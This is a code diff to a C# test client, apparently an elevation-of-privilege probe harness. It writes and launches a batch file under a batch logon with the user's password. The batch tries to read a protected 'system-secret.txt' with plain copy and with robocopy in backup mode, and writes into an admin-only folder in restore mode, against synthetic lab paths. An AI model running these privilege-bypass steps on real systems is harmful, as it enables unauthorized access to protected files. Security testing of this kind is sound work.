@@ -609,24 +609,30 @@ internal static class Client
         Emit($"PRIVLAUNCH_BEGIN user={Environment.UserName} sid={selfSid} rounds={rounds} session={System.Diagnostics.Process.GetCurrentProcess().SessionId}");
         string childOut = _outPath + ".batchp";
         try { if (File.Exists(childOut)) File.Delete(childOut); } catch { }
-        string dll = typeof(Client).Assembly.Location;
-        string dotnet = Environment.ProcessPath ?? "dotnet";
         string cmdExe = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.System), "cmd.exe");
         string cmdFile = Path.Combine(_root, "out", $"batch-child-{_train}.cmd");
         string whoamiProbe = Path.Combine(_root, "out", $"batch-token-{_train}.txt");
+        string copyProbe = Path.Combine(_root, "out", $"batch-copy-{_train}.txt");
+        string backupProbe = Path.Combine(_root, "out", $"batch-backup-{_train}.txt");
+        string restoreProbe = Path.Combine(_root, "out", $"batch-restore-{_train}.txt");
+        string restoreSource = Path.Combine(_root, "out", $"batch-restore-source-{_train}.txt");
+        File.WriteAllText(restoreSource, "SYNTH-EOP416R3-BATCH-RESTORE-" + _train);
         string batchCmd = string.Join("\r\n", new[]
         {
             "@echo off",
             "whoami /user /priv /groups > \"" + whoamiProbe + "\" 2>&1",
-            "\"" + dotnet + "\" \"" + dll + "\" client privbatch " + rounds + " eop416r3 \"" + _root + "\" \"" + childOut + "\" " +
-                _train + " \"" + _machineAdminSid + "\" \"" + _otherSid + "\" " + _label + " \"" + _password + "\" > \"" +
-                childOut + ".stdout\" 2> \"" + childOut + ".stderr\"",
+            "copy \"C:\\eop416r3\\protected\\system-secret.txt\" \"" + Path.Combine(_root, "out", $"batch-normalcopy-{_train}.txt") + "\" > \"" + copyProbe + "\" 2>&1",
+            "echo NORMALCOPY_EXIT=%ERRORLEVEL% >> \"" + copyProbe + "\"",
+            "robocopy \"C:\\eop416r3\\protected\" \"" + Path.Combine(_root, "out", $"batch-backup-{_train}") + "\" system-secret.txt /B /R:0 /W:0 /NP > \"" + backupProbe + "\" 2>&1",
+            "echo ROBOCOPY_EXIT=%ERRORLEVEL% >> \"" + backupProbe + "\"",
+            "robocopy \"" + Path.Combine(_root, "out") + "\" \"C:\\eop416r3\\protected\\admin-only\" batch-restore-source-" + _train + ".txt /B /R:0 /W:0 /NP > \"" + restoreProbe + "\" 2>&1",
+            "echo RESTORE_EXIT=%ERRORLEVEL% >> \"" + restoreProbe + "\"",
             ""
         });
         File.WriteAllText(cmdFile, batchCmd);
         string childArgs = "/c \"" + cmdFile + "\"";
-        Emit($"PRIVLAUNCH_ARGS dotnet={dotnet} dll={dll} cmdFile={cmdFile} childArgs={childArgs}");
-        bool ok = Native.StartBatchLogonProcess(Environment.UserName, _password, cmdExe, childArgs, 60000, out int pid, out string detail);
+        Emit($"PRIVLAUNCH_ARGS cmdFile={cmdFile} childArgs={childArgs}");
+        bool ok = Native.StartBatchLogonProcess(Environment.UserName, _password, cmdExe, childArgs, 30000, out int pid, out string detail);
         Emit($"PRIVLAUNCH ok={ok} pid={pid} detail={detail}");
         if (pid > 0)
         {
@@ -638,7 +644,7 @@ internal static class Client
             }
             catch { }
         }
-        foreach (string probe in new[] { whoamiProbe })
+        foreach (string probe in new[] { whoamiProbe, copyProbe, backupProbe, restoreProbe })
         {
             if (File.Exists(probe))
             {
@@ -649,22 +655,9 @@ internal static class Client
                 Emit("BATCH_PROBE_MISSING " + probe);
             }
         }
-        foreach (string suffix in new[] { ".stdout", ".stderr" })
-        {
-            string dump = childOut + suffix;
-            if (File.Exists(dump))
-            {
-                foreach (string line in File.ReadAllLines(dump)) Emit("BATCH_STREAM" + suffix + " " + line);
-            }
-        }
-        if (File.Exists(childOut))
-        {
-            foreach (string line in File.ReadAllLines(childOut)) Emit("BATCH " + line);
-        }
-        else
-        {
-            Emit("BATCH_OUTPUT_MISSING " + childOut);
-        }
+        string normalCopy = Path.Combine(_root, "out", $"batch-normalcopy-{_train}.txt");
+        string backupCopy = Path.Combine(_root, "out", $"batch-backup-{_train}", "system-secret.txt");
+        Emit($"PRIVLAUNCH_RESULT normalCopyExists={File.Exists(normalCopy)} backupCopyExists={File.Exists(backupCopy)} restoreDestExists={File.Exists(Path.Combine(_root, "protected", "admin-only", $"batch-restore-source-{_train}.txt"))}");
     }
 
     private static string AdminPath() => Path.Combine(_root, "protected", "admin-secret.txt");
